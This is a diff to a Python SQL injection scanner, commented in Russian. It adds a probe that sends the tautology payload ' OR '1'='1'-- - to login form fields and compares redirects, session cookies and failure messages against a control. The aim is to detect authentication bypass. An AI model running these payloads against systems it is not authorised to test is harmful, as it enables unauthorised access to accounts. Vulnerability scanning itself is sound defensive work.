@@ -109,8 +109,11 @@ def fetch(ip, tls, host, path, port=None, method="GET", headers=None, body=None,
         text = data.decode("utf-8", "replace")
         status = resp.status
         server = resp.getheader("Server", "")
+        location = resp.getheader("Location", "") or ""
+        set_cookie = resp.getheader("Set-Cookie", "") or ""
         conn.close()
-        return {"status": status, "len": len(text), "text": text, "elapsed": elapsed, "server": server}
+        return {"status": status, "len": len(text), "text": text, "elapsed": elapsed, "server": server,
+                "location": location, "set_cookie": set_cookie}
     finally:
         try:
             raw.close()
@@ -264,6 +267,35 @@ def probe_boolean(send, field, base):
     return None
 
 
+BYPASS_TRUE = "' OR '1'='1'-- -"
+BYPASS_FALSE = "' OR '1'='2'-- -"
+FAIL_WORDS = re.compile(r"invalid|incorrect|failed|failure|wrong|denied|unauthor|"
+                        r"неверн|ошибк|не удал|неправиль|отказ|повтор", re.I)
+
+
+def probe_bypass(send, field, base):
+    """Проверяет не «отдаёт ли сервер SQL-ошибку», а «принимает ли форма инъекцию»: тавтология
+    ' OR '1'='1 должна дать признак УСПЕШНОГО входа (редирект/сессия/исчез текст ошибки), а контрольный
+    ' OR '1'='2 — вести себя как обычный неуспешный вход. Так ловится классический обход аутентификации."""
+    rt = send(BYPASS_TRUE)
+    rf = send(BYPASS_FALSE)
+    if not rt or not rf:
+        return None
+    redir = lambda r: 300 <= r["status"] < 400
+    cookie = lambda r: bool(r.get("set_cookie"))
+    reasons = []
+    if redir(rt) and not redir(rf) and not redir(base):
+        reasons.append(f"' OR '1'='1 → {rt['status']} {rt.get('location', '')[:60]}, контроль ' OR '1'='2 → {rf['status']}")
+    if cookie(rt) and not cookie(rf) and not cookie(base):
+        reasons.append("тавтология выдаёт сессионную cookie, контрольный запрос — нет")
+    if FAIL_WORDS.search(base["text"]) and FAIL_WORDS.search(rf["text"]) and not FAIL_WORDS.search(rt["text"]):
+        reasons.append("признак неудачного входа исчез при ' OR '1'='1, но остался у контроля")
+    if reasons:
+        return {"param": field, "test": "auth_bypass", "payload": BYPASS_TRUE, "confidence": "высокая",
+                "evidence": "обход входа — форма приняла инъекцию: " + "; ".join(reasons)}
+    return None
+
+
 def probe_time(send, field, baseline_rtt, templates=TIME_PAYLOADS):
     for tmpl in templates:
         payload = tmpl.format(SLEEP)
@@ -308,10 +340,14 @@ def test_headers(req_headers, base):
     return findings
 
 
-def run_probes(send, field, base, baseline_rtt, mode, time_templates=TIME_PAYLOADS):
+def run_probes(send, field, base, baseline_rtt, mode, time_templates=TIME_PAYLOADS, bypass=False):
     """Гоняет по полю нужные для режима тесты, возвращает первую находку (или None)."""
     if mode in ("sqli_scan", "sqli_error_based", "sqli_forms"):
         f = probe_error(send, field, base)
+        if f:
+            return f
+    if bypass and mode in ("sqli_scan", "sqli_forms", "sqli_boolean_blind"):
+        f = probe_bypass(send, field, base)   # «форме можно задать инъекцию» (обход входа) — приоритетнее divergence
         if f:
             return f
     if mode in ("sqli_scan", "sqli_boolean_blind", "sqli_forms"):
@@ -377,7 +413,7 @@ def audit_forms(mode, ip, tls, host, port, base_path, base_page, notes):
         label = f"{method} {action_path.split('?', 1)[0]}"
         for field in targets:
             try:
-                f = run_probes(make_send(field), field, form_base, baseline_rtt, mode, time_templates)
+                f = run_probes(make_send(field), field, form_base, baseline_rtt, mode, time_templates, bypass=True)
             except RuntimeError:
                 notes.append("достигнут лимит запросов, проверка форм остановлена")
                 return findings
